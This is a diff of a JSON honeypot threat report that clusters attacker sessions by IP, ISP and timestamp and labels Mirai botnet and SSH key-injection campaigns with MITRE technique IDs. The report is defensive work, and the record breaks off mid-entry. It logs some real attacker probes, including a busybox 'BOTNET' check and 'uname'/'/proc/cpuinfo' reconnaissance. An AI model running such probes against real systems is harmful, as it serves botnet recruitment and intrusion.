-        "195.178.110.228"
-      ],
-      "unique_ip_count": 1,
-      "sequence_hash": "5b7e85ed0d3a9257",
-      "ttps": [],
-      "representative_commands": [
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_86d8e5b7593308dc25a8095ebc56b99f_small_control'\"'\"' '\"'\"'check_86d8e5b7593308dc25a8095ebc56b99f'\"'\"''",
-        "printf '\\n%s|%s\\n' 'check_86d8e5b7593308dc25a8095ebc56b99f_small_control' 'check_86d8e5b7593308dc25a8095ebc56b99f'",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_86d8e5b7593308dc25a8095ebc56b99f_small_math'\"'\"' \"$((623*339+86))\"'",
-        "(623*339+86",
-        "printf '\\n%s|%s\\n' 'check_86d8e5b7593308dc25a8095ebc56b99f_small_math' \")\"",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_86d8e5b7593308dc25a8095ebc56b99f_small_pid'\"'\"' \"$$\"'",
-        "printf '\\n%s|%s\\n' 'check_86d8e5b7593308dc25a8095ebc56b99f_small_pid' \"$$\"",
-        "sh -c 'set -- '\"'\"'check_86d8e5b7593308dc25a8095ebc56b99f_arg1'\"'\"' '\"'\"'check_86d8e5b7593308dc25a8095ebc56b99f_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_86d8e5b7593308dc25a8095ebc56b99f_small_positional'\"'\"' \"$#|$1|$2\"'",
-        "set -- 'check_86d8e5b7593308dc25a8095ebc56b99f_arg1' 'check_86d8e5b7593308dc25a8095ebc56b99f_arg2'; printf '\\n%s|%s\\n' 'check_86d8e5b7593308dc25a8095ebc56b99f_small_positional' \"$#|$1|$2\"",
-        "sh -c 'f_check_86d8e5b7593308dc25a8095ebc56b99f() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_86d8e5b7593308dc25a8095ebc56b99f_small_function'\"'\"' \"$1|$#\"; }; f_check_86d8e5b7593308dc25a8095ebc56b99f '\"'\"'check_86d8e5b7593308dc25a8095ebc56b99f_function_value'\"'\"''"
-      ],
-      "members": [
-        {
-          "session_id": "IR-1d4977fa89a6",
-          "src_ip": "195.178.110.228",
-          "country": "NL",
-          "isp": "TECHOFF SRV LIMITED",
-          "command_count": 42,
-          "timestamp": "2026-11-30T04:44:45.564966Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-026",
-      "is_campaign": false,
-      "campaign_name": null,
-      "campaign_severity": null,
-      "campaign_description": null,
-      "matched_campaigns": [],
-      "session_count": 1,
-      "unique_ips": [
-        "195.178.110.228"
-      ],
-      "unique_ip_count": 1,
-      "sequence_hash": "f59635b017d5519b",
-      "ttps": [],
-      "representative_commands": [
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_37fe7a2fb6015e4f5bb114607398fad7_small_control'\"'\"' '\"'\"'check_37fe7a2fb6015e4f5bb114607398fad7'\"'\"''",
-        "printf '\\n%s|%s\\n' 'check_37fe7a2fb6015e4f5bb114607398fad7_small_control' 'check_37fe7a2fb6015e4f5bb114607398fad7'",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_37fe7a2fb6015e4f5bb114607398fad7_small_math'\"'\"' \"$((377*559+76))\"'",
-        "(377*559+76",
-        "printf '\\n%s|%s\\n' 'check_37fe7a2fb6015e4f5bb114607398fad7_small_math' \")\"",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_37fe7a2fb6015e4f5bb114607398fad7_small_pid'\"'\"' \"$$\"'",
-        "printf '\\n%s|%s\\n' 'check_37fe7a2fb6015e4f5bb114607398fad7_small_pid' \"$$\"",
-        "sh -c 'set -- '\"'\"'check_37fe7a2fb6015e4f5bb114607398fad7_arg1'\"'\"' '\"'\"'check_37fe7a2fb6015e4f5bb114607398fad7_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_37fe7a2fb6015e4f5bb114607398fad7_small_positional'\"'\"' \"$#|$1|$2\"'",
-        "set -- 'check_37fe7a2fb6015e4f5bb114607398fad7_arg1' 'check_37fe7a2fb6015e4f5bb114607398fad7_arg2'; printf '\\n%s|%s\\n' 'check_37fe7a2fb6015e4f5bb114607398fad7_small_positional' \"$#|$1|$2\"",
-        "sh -c 'f_check_37fe7a2fb6015e4f5bb114607398fad7() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_37fe7a2fb6015e4f5bb114607398fad7_small_function'\"'\"' \"$1|$#\"; }; f_check_37fe7a2fb6015e4f5bb114607398fad7 '\"'\"'check_37fe7a2fb6015e4f5bb114607398fad7_function_value'\"'\"''"
-      ],
-      "members": [
-        {
-          "session_id": "IR-1dfe6dd9f5df",
-          "src_ip": "195.178.110.228",
-          "country": "NL",
-          "isp": "TECHOFF SRV LIMITED",
-          "command_count": 42,
-          "timestamp": "2026-11-30T04:46:05.864566Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-027",
-      "is_campaign": false,
-      "campaign_name": null,
-      "campaign_severity": null,
-      "campaign_description": null,
-      "matched_campaigns": [],
-      "session_count": 1,
-      "unique_ips": [
-        "195.178.110.228"
-      ],
-      "unique_ip_count": 1,
-      "sequence_hash": "21526dd43373a717",
-      "ttps": [],
-      "representative_commands": [
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_4d655951af784d7abce404a9a7416c86_small_control'\"'\"' '\"'\"'check_4d655951af784d7abce404a9a7416c86'\"'\"''",
-        "printf '\\n%s|%s\\n' 'check_4d655951af784d7abce404a9a7416c86_small_control' 'check_4d655951af784d7abce404a9a7416c86'",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_4d655951af784d7abce404a9a7416c86_small_math'\"'\"' \"$((871*73+26))\"'",
-        "(871*73+26",
-        "printf '\\n%s|%s\\n' 'check_4d655951af784d7abce404a9a7416c86_small_math' \")\"",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_4d655951af784d7abce404a9a7416c86_small_pid'\"'\"' \"$$\"'",
-        "printf '\\n%s|%s\\n' 'check_4d655951af784d7abce404a9a7416c86_small_pid' \"$$\"",
-        "sh -c 'set -- '\"'\"'check_4d655951af784d7abce404a9a7416c86_arg1'\"'\"' '\"'\"'check_4d655951af784d7abce404a9a7416c86_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_4d655951af784d7abce404a9a7416c86_small_positional'\"'\"' \"$#|$1|$2\"'",
-        "set -- 'check_4d655951af784d7abce404a9a7416c86_arg1' 'check_4d655951af784d7abce404a9a7416c86_arg2'; printf '\\n%s|%s\\n' 'check_4d655951af784d7abce404a9a7416c86_small_positional' \"$#|$1|$2\"",
-        "sh -c 'f_check_4d655951af784d7abce404a9a7416c86() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_4d655951af784d7abce404a9a7416c86_small_function'\"'\"' \"$1|$#\"; }; f_check_4d655951af784d7abce404a9a7416c86 '\"'\"'check_4d655951af784d7abce404a9a7416c86_function_value'\"'\"''"
-      ],
-      "members": [
-        {
-          "session_id": "IR-6da8837a443e",
-          "src_ip": "195.178.110.228",
-          "country": "NL",
-          "isp": "TECHOFF SRV LIMITED",
-          "command_count": 42,
-          "timestamp": "2026-11-30T04:47:21.551182Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-028",
-      "is_campaign": false,
-      "campaign_name": null,
-      "campaign_severity": null,
-      "campaign_description": null,
-      "matched_campaigns": [],
-      "session_count": 1,
-      "unique_ips": [
-        "195.178.110.228"
-      ],
-      "unique_ip_count": 1,
-      "sequence_hash": "fd4af8140745c4d4",
-      "ttps": [],
-      "representative_commands": [
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_4bd2efc8a2f6b5fad6de043cead4fe60_small_control'\"'\"' '\"'\"'check_4bd2efc8a2f6b5fad6de043cead4fe60'\"'\"''",
-        "printf '\\n%s|%s\\n' 'check_4bd2efc8a2f6b5fad6de043cead4fe60_small_control' 'check_4bd2efc8a2f6b5fad6de043cead4fe60'",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_4bd2efc8a2f6b5fad6de043cead4fe60_small_math'\"'\"' \"$((468*934+11))\"'",
-        "(468*934+11",
-        "printf '\\n%s|%s\\n' 'check_4bd2efc8a2f6b5fad6de043cead4fe60_small_math' \")\"",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_4bd2efc8a2f6b5fad6de043cead4fe60_small_pid'\"'\"' \"$$\"'",
-        "printf '\\n%s|%s\\n' 'check_4bd2efc8a2f6b5fad6de043cead4fe60_small_pid' \"$$\"",
-        "sh -c 'set -- '\"'\"'check_4bd2efc8a2f6b5fad6de043cead4fe60_arg1'\"'\"' '\"'\"'check_4bd2efc8a2f6b5fad6de043cead4fe60_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_4bd2efc8a2f6b5fad6de043cead4fe60_small_positional'\"'\"' \"$#|$1|$2\"'",
-        "set -- 'check_4bd2efc8a2f6b5fad6de043cead4fe60_arg1' 'check_4bd2efc8a2f6b5fad6de043cead4fe60_arg2'; printf '\\n%s|%s\\n' 'check_4bd2efc8a2f6b5fad6de043cead4fe60_small_positional' \"$#|$1|$2\"",
-        "sh -c 'f_check_4bd2efc8a2f6b5fad6de043cead4fe60() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_4bd2efc8a2f6b5fad6de043cead4fe60_small_function'\"'\"' \"$1|$#\"; }; f_check_4bd2efc8a2f6b5fad6de043cead4fe60 '\"'\"'check_4bd2efc8a2f6b5fad6de043cead4fe60_function_value'\"'\"''"
-      ],
-      "members": [
-        {
-          "session_id": "IR-5e11e6d80ad5",
-          "src_ip": "195.178.110.228",
-          "country": "NL",
-          "isp": "TECHOFF SRV LIMITED",
-          "command_count": 42,
-          "timestamp": "2026-11-30T04:48:36.783178Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-029",
-      "is_campaign": false,
-      "campaign_name": null,
-      "campaign_severity": null,
-      "campaign_description": null,
-      "matched_campaigns": [],
-      "session_count": 1,
-      "unique_ips": [
-        "195.178.110.228"
-      ],
-      "unique_ip_count": 1,
-      "sequence_hash": "1342a852dda79757",
-      "ttps": [],
-      "representative_commands": [
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_c3896241cfb25298d2cfcacd610673b8_small_control'\"'\"' '\"'\"'check_c3896241cfb25298d2cfcacd610673b8'\"'\"''",
-        "printf '\\n%s|%s\\n' 'check_c3896241cfb25298d2cfcacd610673b8_small_control' 'check_c3896241cfb25298d2cfcacd610673b8'",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_c3896241cfb25298d2cfcacd610673b8_small_math'\"'\"' \"$((208*379+6))\"'",
-        "(208*379+6",
-        "printf '\\n%s|%s\\n' 'check_c3896241cfb25298d2cfcacd610673b8_small_math' \")\"",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_c3896241cfb25298d2cfcacd610673b8_small_pid'\"'\"' \"$$\"'",
-        "printf '\\n%s|%s\\n' 'check_c3896241cfb25298d2cfcacd610673b8_small_pid' \"$$\"",
-        "sh -c 'set -- '\"'\"'check_c3896241cfb25298d2cfcacd610673b8_arg1'\"'\"' '\"'\"'check_c3896241cfb25298d2cfcacd610673b8_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_c3896241cfb25298d2cfcacd610673b8_small_positional'\"'\"' \"$#|$1|$2\"'",
-        "set -- 'check_c3896241cfb25298d2cfcacd610673b8_arg1' 'check_c3896241cfb25298d2cfcacd610673b8_arg2'; printf '\\n%s|%s\\n' 'check_c3896241cfb25298d2cfcacd610673b8_small_positional' \"$#|$1|$2\"",
-        "sh -c 'f_check_c3896241cfb25298d2cfcacd610673b8() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_c3896241cfb25298d2cfcacd610673b8_small_function'\"'\"' \"$1|$#\"; }; f_check_c3896241cfb25298d2cfcacd610673b8 '\"'\"'check_c3896241cfb25298d2cfcacd610673b8_function_value'\"'\"''"
-      ],
-      "members": [
-        {
-          "session_id": "IR-d2f1bbb75224",
-          "src_ip": "195.178.110.228",
-          "country": "NL",
-          "isp": "TECHOFF SRV LIMITED",
-          "command_count": 42,
-          "timestamp": "2026-11-30T04:49:52.497087Z"
-        }
-      ]
-    },
-    {
-      "cluster_id": "CLU-030",
       "is_campaign": true,
       "campaign_name": "Mirai/IoT Botnet",
       "campaign_severity": "HIGH",
@@ -1127,7 +767,7 @@
           "pattern_total": 3
         }
       ],
-      "session_count": 1,
+      "session_count": 5,
       "unique_ips": [
         "160.119.66.206"
       ],
@@ -1161,17 +801,155 @@
       ],
       "members": [
         {
-          "session_id": "IR-75623f099036",
+          "session_id": "IR-d1a6061098a4",
           "src_ip": "160.119.66.206",
           "country": "NL",
           "isp": "HostMem",
           "command_count": 6,
-          "timestamp": "2026-11-30T02:44:21.948231Z"
+          "timestamp": "2026-11-30T08:31:55.773200Z"
+        },
+        {
+          "session_id": "IR-025b6ada49b8",
+          "src_ip": "160.119.66.206",
+          "country": "NL",
+          "isp": "HostMem",
+          "command_count": 6,
+          "timestamp": "2026-11-30T11:16:11.084382Z"
+        },
+        {
+          "session_id": "IR-5ef3ab49ca1e",
+          "src_ip": "160.119.66.206",
+          "country": "NL",
+          "isp": "HostMem",
+          "command_count": 6,
+          "timestamp": "2026-11-30T20:27:07.290297Z"
         }
       ]
     },
     {
-      "cluster_id": "CLU-031",
+      "cluster_id": "CLU-010",
+      "is_campaign": true,
+      "campaign_name": "Mirai/IoT Botnet",
+      "campaign_severity": "HIGH",
+      "campaign_description": "Mirai-family IoT botnet. Executes busybox payloads for DDoS bot recruitment.",
+      "matched_campaigns": [
+        {
+          "name": "Mirai/IoT Botnet",
+          "ttps": [
+            "T1105",
+            "T1059.004"
+          ],
+          "severity": "HIGH",
+          "description": "Mirai-family IoT botnet. Executes busybox payloads for DDoS bot recruitment.",
+          "pattern_hits": 2,
+          "pattern_total": 3
+        }
+      ],
+      "session_count": 1,
+      "unique_ips": [
+        "154.219.116.232"
+      ],
+      "unique_ip_count": 1,
+      "sequence_hash": "29bae250102b7849",
+      "ttps": [
+        {
+          "id": "T1082",
+          "name": "System Information Discovery"
+        },
+        {
+          "id": "T1592",
+          "name": "Gather Victim Host Info"
+        },
+        {
+          "id": "T1105",
+          "name": "T1105"
+        },
+        {
+          "id": "T1059.004",
+          "name": "T1059.004"
+        }
+      ],
+      "representative_commands": [
+        "linuxshell",
+        "sh",
+        "/bin/busybox BOTNET 2>/dev/null; /usr/bin/busybox BOTNET 2>/dev/null; /sbin/busybox BOTNET 2>/dev/null; /usr/sbin/busybox BOTNET 2>/dev/null; busybox BOTNET 2>/dev/null",
+        "echo \"23BP\"\"_ARCH\"\"_BEGIN\"; uname -a; uname -m; cat /proc/cpuinfo; echo \"23BP\"\"_ARCH\"\"_END\""
+      ],
+      "members": [
+        {
+          "session_id": "IR-229e7782a707",
+          "src_ip": "154.219.116.232",
+          "country": "HK",
+          "isp": "vape",
+          "command_count": 4,
+          "timestamp": "2026-11-30T06:39:34.047370Z"
+        }
+      ]
+    },
+    {
+      "cluster_id": "CLU-011",
+      "is_campaign": false,
+      "campaign_name": null,
+      "campaign_severity": null,
+      "campaign_description": null,
+      "matched_campaigns": [],
+      "session_count": 1,
+      "unique_ips": [
+        "170.231.237.214"
+      ],
+      "unique_ip_count": 1,
+      "sequence_hash": "32ff223bacb4d675",
+      "ttps": [],
+      "representative_commands": [
+        "Accept: */*",
+        "Accept-Encoding: identity",
+        "Accept-Language: en-US;q=0.8,en;q=0.7",
+        "User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/14.1.1 Safari/605.1.15"
+      ],
+      "members": [
+        {
+          "session_id": "IR-38f58b4eb874",
+          "src_ip": "170.231.237.214",
+          "country": "CH",
+          "isp": "GRUPO PANAGLOBAL 15 S.A",
+          "command_count": 4,
+          "timestamp": "2026-11-30T13:29:26.159789Z"
+        }
+      ]
+    },
+    {
+      "cluster_id": "CLU-012",
+      "is_campaign": false,
+      "campaign_name": null,
+      "campaign_severity": null,
+      "campaign_description": null,
+      "matched_campaigns": [],
+      "session_count": 1,
+      "unique_ips": [
+        "3.139.191.225"
+      ],
+      "unique_ip_count": 1,
+      "sequence_hash": "76137e8a8d2442cc",
+      "ttps": [],
+      "representative_commands": [
+        "Accept: */*",
+        "Accept-Encoding: identity",
+        "Accept-Language: en-US;q=0.8,en;q=0.7",
+        "User-Agent: ApcosysBot/1.0 (+https://apcosys.net)"
+      ],
+      "members": [
+        {
+          "session_id": "IR-998bab5f49c7",
+          "src_ip": "3.139.191.225",
+          "country": "US",
+          "isp": "Amazon Technologies Inc.",
+          "command_count": 4,
+          "timestamp": "2026-11-30T13:30:17.870680Z"
+        }
+      ]
+    },
+    {
+      "cluster_id": "CLU-013",
       "is_campaign": false,
       "campaign_name": null,
       "campaign_severity": null,
@@ -1179,9 +957,11 @@
       "matched_campaigns": [],
       "session_count": 3,
       "unique_ips": [
-        "2.26.255.47"
+        "138.124.116.194",
+        "138.124.124.212",
+        "138.124.124.210"
       ],
-      "unique_ip_count": 1,
+      "unique_ip_count": 3,
       "sequence_hash": "bf1c9b4a861be0d0",
       "ttps": [],
       "representative_commands": [
@@ -1192,17 +972,33 @@
       ],
       "members": [
         {
-          "session_id": "IR-1c6632df8c98",
-          "src_ip": "2.26.255.47",
-          "country": "PL",
-          "isp": "NODE HOST LIMITED",
+          "session_id": "IR-0204a222dd9b",
+          "src_ip": "138.124.124.212",
+          "country": "FI",
+          "isp": "AEZA GROUP LLC",
           "command_count": 4,
-          "timestamp": "2026-11-30T04:36:48.932780Z"
+          "timestamp": "2026-11-30T14:43:11.920241Z"
+        },
+        {
+          "session_id": "IR-f7b3cc0d3448",
+          "src_ip": "138.124.116.194",
+          "country": "FI",
+          "isp": "AEZA GROUP LLC",
+          "command_count": 4,
+          "timestamp": "2026-11-30T14:55:29.217285Z"
+        },
+        {
+          "session_id": "IR-a4dcf1076c6c",
+          "src_ip": "138.124.124.210",
+          "country": "FI",
+          "isp": "AEZA GROUP LLC",
+          "command_count": 4,
+          "timestamp": "2026-11-30T14:57:31.191278Z"
         }
       ]
     },
     {
-      "cluster_id": "CLU-032",
+      "cluster_id": "CLU-014",
       "is_campaign": false,
       "campaign_name": null,
       "campaign_severity": null,
@@ -1210,77 +1006,60 @@
       "matched_campaigns": [],
       "session_count": 1,
       "unique_ips": [
-        "216.218.206.69"
+        "165.154.29.157"
       ],
       "unique_ip_count": 1,
-      "sequence_hash": "464b8b2430f44c1c",
+      "sequence_hash": "d391e788f7f56d56",
       "ttps": [],
       "representative_commands": [
-        "User-Agent: Mozilla/5.0 (Windows NT 10.0; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/116.0.0.0 Safari/537.36",
-        "Accept: */*",
-        "Accept-Encoding: gzip"
+        "USER test",
+        "USER test",
+        "USER test",
+        "USER test"
       ],
       "members": [
         {
-          "session_id": "IR-3a78c6e4c7aa",
-          "src_ip": "216.218.206.69",
-          "country": "US",
-          "isp": "The Shadowserver Foundation, Inc.",
-          "command_count": 3,
-          "timestamp": "2026-11-30T02:05:50.701772Z"
+          "session_id": "IR-6689d4ba4975",
+          "src_ip": "165.154.29.157",
+          "country": "SG",
+          "isp": "UCLOUD INFORMATION TECHNOLOGY (HK) LIMITED",
+          "command_count": 4,
+          "timestamp": "2026-11-30T19:18:23.494341Z"
         }
       ]
     },
     {
-      "cluster_id": "CLU-033",
+      "cluster_id": "CLU-015",
       "is_campaign": false,
       "campaign_name": null,
       "campaign_severity": null,
       "campaign_description": null,
       "matched_campaigns": [],
-      "session_count": 3,
+      "session_count": 1,
       "unique_ips": [
-        "35.206.177.22",
-        "35.206.153.174",
-        "35.206.152.188"
+        "172.236.228.198"
       ],
-      "unique_ip_count": 3,
-      "sequence_hash": "525eaacb33b1f0dd",
+      "unique_ip_count": 1,
+      "sequence_hash": "0084449e5825fe2e",
       "ttps": [],
       "representative_commands": [
-        "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/127.0.0.0 Safari/537.36",
-        "Accept-Encoding: gzip",
-        "Connection: close"
+        "User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 13_1) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/108.0.0.0 Safari/537.36",
+        "Accept: */*",
+        "Accept-Encoding: gzip"
       ],
       "members": [
         {
-          "session_id": "IR-05b2240d85ea",
-          "src_ip": "35.206.177.22",
-          "country": "BE",
-          "isp": "Google LLC",
+          "session_id": "IR-56b85ad47b24",
+          "src_ip": "172.236.228.198",
+          "country": "US",
+          "isp": "Linode",
           "command_count": 3,
-          "timestamp": "2026-11-30T02:21:49.097047Z"
-        },
-        {
-          "session_id": "IR-85ecff9986f8",
-          "src_ip": "35.206.153.174",
-          "country": "BE",
-          "isp": "Google LLC",
-          "command_count": 3,
-          "timestamp": "2026-11-30T02:34:20.796517Z"
-        },
-        {
-          "session_id": "IR-e6284b946bc8",
-          "src_ip": "35.206.152.188",
-          "country": "BE",
-          "isp": "Google LLC",
-          "command_count": 3,
-          "timestamp": "2026-11-30T02:55:30.104578Z"
+          "timestamp": "2026-11-30T10:57:46.936032Z"
         }
       ]
     },
     {
-      "cluster_id": "CLU-034",
+      "cluster_id": "CLU-016",
       "is_campaign": true,
       "campaign_name": "mdrfckr SSH Key Injection",
       "campaign_severity": "HIGH",
@@ -1299,24 +1078,31 @@
           "pattern_total": 3
         }
       ],
-      "session_count": 23,
+      "session_count": 35,
       "unique_ips": [
-        "190.1.59.148",
-        "43.133.165.156",
-        "186.96.158.180",
-        "66.116.253.148",
-        "185.143.197.45",
-        "43.167.253.83",
-        "165.154.207.2",
-        "197.248.178.226",
-        "196.189.124.195",
-        "107.174.137.235",
-        "95.255.158.96",
-        "51.68.151.167",
-        "41.33.45.100",
-        "183.91.11.36"
+        "172.203.134.70",
+        "122.160.221.219",
+        "185.28.61.19",
+        "124.174.7.42",
+        "202.165.28.182",
+        "81.192.46.45",
+        "101.126.26.93",
+        "158.178.141.16",
+        "85.198.19.239",
+        "41.82.40.45",
+        "78.44.192.210",
+        "197.248.207.139",
+        "103.43.191.43",
+        "78.142.230.207",
+        "151.33.231.195",
+        "186.158.183.66",
+        "102.88.137.80",
+        "114.34.106.146",
+        "220.118.173.234",
+        "118.193.45.134",
+        "82.200.235.132"
       ],
-      "unique_ip_count": 14,
+      "unique_ip_count": 21,
       "sequence_hash": "98af0db988d5971c",
       "ttps": [
         {
@@ -1346,121 +1132,220 @@
       ],
       "members": [
         {
-          "session_id": "IR-85aa5631427a",
-          "src_ip": "197.248.178.226",
+          "session_id": "IR-1876038db823",
+          "src_ip": "197.248.207.139",
           "country": "KE",
           "isp": "Safaricom Limited",
           "command_count": 2,
-          "timestamp": "2026-11-30T00:17:02.750901Z"
+          "timestamp": "2026-11-30T05:02:44.439120Z"
         },
         {
-          "session_id": "IR-e29680e42722",
-          "src_ip": "43.167.253.83",
-          "country": "JP",
-          "isp": "ACEVILLE PTE.LTD.",
+          "session_id": "IR-864808b17441",
+          "src_ip": "202.165.28.182",
+          "country": "MY",
+          "isp": "TM TECHNOLOGY SERVICES SDN. BHD.",
           "command_count": 2,
-          "timestamp": "2026-11-30T00:20:03.819368Z"
+          "timestamp": "2026-11-30T05:02:49.962640Z"
         },
         {
-          "session_id": "IR-ac83f9dfcb6f",
-          "src_ip": "51.68.151.167",
-          "country": "PL",
-          "isp": "OVH Sp. z o. o.",
+          "session_id": "IR-6453d951068c",
+          "src_ip": "82.200.235.132",
+          "country": "KZ",
+          "isp": "LLC KOKOS.KZ",
           "command_count": 2,
-          "timestamp": "2026-11-30T00:26:53.198004Z"
+          "timestamp": "2026-11-30T05:05:06.365762Z"
         },
         {
-          "session_id": "IR-468370e13446",
-          "src_ip": "190.1.59.148",
-          "country": "AR",
-          "isp": "BVNET S.A.",
+          "session_id": "IR-8f2872519111",
+          "src_ip": "103.43.191.43",
+          "country": "HK",
+          "isp": "West263 International Limited",
           "command_count": 2,
-          "timestamp": "2026-11-30T00:28:09.844953Z"
+          "timestamp": "2026-11-30T06:52:08.894106Z"
         },
         {
-          "session_id": "IR-3452571ad9ca",
-          "src_ip": "41.33.45.100",
-          "country": "EG",
-          "isp": "TE Data",
+          "session_id": "IR-6bed6d094377",
+          "src_ip": "114.34.106.146",
+          "country": "TW",
+          "isp": "Chunghwa Telecom Data Communication Business Group",
           "command_count": 2,
-          "timestamp": "2026-11-30T00:33:06.211606Z"
+          "timestamp": "2026-11-30T08:55:28.491166Z"
         },
         {
-          "session_id": "IR-36ce383d160d",
-          "src_ip": "107.174.137.235",
+          "session_id": "IR-fa364c4dc9fe",
+          "src_ip": "172.203.134.70",
           "country": "US",
-          "isp": "RackNerd LLC",
+          "isp": "Microsoft Limited",
           "command_count": 2,
-          "timestamp": "2026-11-30T00:33:34.396459Z"
+          "timestamp": "2026-11-30T09:14:10.164005Z"
         },
         {
-          "session_id": "IR-852c8dee1271",
-          "src_ip": "43.133.165.156",
-          "country": "JP",
-          "isp": "Tencent Building, Kejizhongyi Avenue",
+          "session_id": "IR-bfeb59aae98c",
+          "src_ip": "85.198.19.239",
+          "country": "IR",
+          "isp": "Asiatech Data Transmission company",
           "command_count": 2,
-          "timestamp": "2026-11-30T00:34:14.095202Z"
+          "timestamp": "2026-11-30T09:21:01.362379Z"
         },
         {
-          "session_id": "IR-377b47bbe491",
-          "src_ip": "165.154.207.2",
-          "country": "US",
-          "isp": "Scloud Pte Ltd t/a Scloud Pte Ltd",
+          "session_id": "IR-c83691fba1ac",
+          "src_ip": "185.28.61.19",
+          "country": "TR",
+          "isp": "Ahmet Onur Guney trading as Onur Bilisim Ve Yazilim Hizmetleri",
           "command_count": 2,
-          "timestamp": "2026-11-30T01:25:39.800210Z"
+          "timestamp": "2026-11-30T09:27:59.854644Z"
         },
         {
-          "session_id": "IR-7631825a0506",
-          "src_ip": "196.189.124.195",
-          "country": "ET",
-          "isp": "Ethio Telecom",
+          "session_id": "IR-ec25379c74d8",
+          "src_ip": "78.142.230.207",
+          "country": "NL",
+          "isp": "Virtual Machine Solutions LLC",
           "command_count": 2,
-          "timestamp": "2026-11-30T01:42:22.674817Z"
+          "timestamp": "2026-11-30T10:04:58.910354Z"
         },
         {
-          "session_id": "IR-bc693ba5d1cc",
-          "src_ip": "186.96.158.180",
-          "country": "MX",
-          "isp": "TOTAL PLAY TELECOMUNICACIONES, S.A.P.I. DE C.V.",
+          "session_id": "IR-312997af0f92",
+          "src_ip": "78.44.192.210",
+          "country": "CZ",
+          "isp": "Vodafone Broadband Internet Services",
           "command_count": 2,
-          "timestamp": "2026-11-30T01:42:46.169156Z"
+          "timestamp": "2026-11-30T10:10:31.393356Z"
         },
         {
-          "session_id": "IR-4989bdc8e815",
-          "src_ip": "183.91.11.36",
-          "country": "VN",
-          "isp": "CMC Telecom Infrastructure Company",
+          "session_id": "IR-54baaf141141",
+          "src_ip": "81.192.46.45",
+          "country": "MA",
+          "isp": "Office National des Postes et Telecommunications ONPT (Maroc Telecom) / IAM",
           "command_count": 2,
-          "timestamp": "2026-11-30T01:45:50.505372Z"
+          "timestamp": "2026-11-30T10:14:02.475463Z"
         },
         {
-          "session_id": "IR-8a0bc90f4554",
-          "src_ip": "66.116.253.148",
+          "session_id": "IR-463f41790a93",
+          "src_ip": "220.118.173.234",
+          "country": "KR",
+          "isp": "Korea Telecom",
+          "command_count": 2,
+          "timestamp": "2026-11-30T10:15:36.648875Z"
+        },
+        {
+          "session_id": "IR-a568cd6406a8",
+          "src_ip": "122.160.221.219",
           "country": "IN",
-          "isp": "P.D.R Solutions FZC",
+          "isp": "ABTS DELHI,",
           "command_count": 2,
-          "timestamp": "2026-11-30T02:17:08.823628Z"
+          "timestamp": "2026-11-30T10:16:13.654261Z"
         },
         {
-          "session_id": "IR-1f3113db0391",
-          "src_ip": "185.143.197.45",
-          "country": "AZ",
-          "isp": "AzInTelecom LLC",
+          "session_id": "IR-97056fa4f458",
+          "src_ip": "102.88.137.80",
+          "country": "NG",
+          "isp": "MTN Nigeria",
           "command_count": 2,
-          "timestamp": "2026-11-30T04:16:15.598150Z"
+          "timestamp": "2026-11-30T11:08:48.252121Z"
         },
         {
-          "session_id": "IR-eed1e4110746",
-          "src_ip": "95.255.158.96",
+          "session_id": "IR-cf4f6e5c5739",
+          "src_ip": "158.178.141.16",
+          "country": "AU",
+          "isp": "Oracle Svenska AB",
+          "command_count": 2,
+          "timestamp": "2026-11-30T15:00:49.676069Z"
+        },
+        {
+          "session_id": "IR-e47313ed7bb3",
+          "src_ip": "118.193.45.134",
+          "country": "HK",
+          "isp": "UCLOUD INFORMATION TECHNOLOGY (HK) LIMITED",
+          "command_count": 2,
+          "timestamp": "2026-11-30T16:05:45.895123Z"
+        },
+        {
+          "session_id": "IR-7eff8290ad20",
+          "src_ip": "186.158.183.66",
+          "country": "AR",
+          "isp": "AMX Argentina S.A.",
+          "command_count": 2,
+          "timestamp": "2026-11-30T16:40:35.041706Z"
+        },
+        {
+          "session_id": "IR-57ccf5991324",
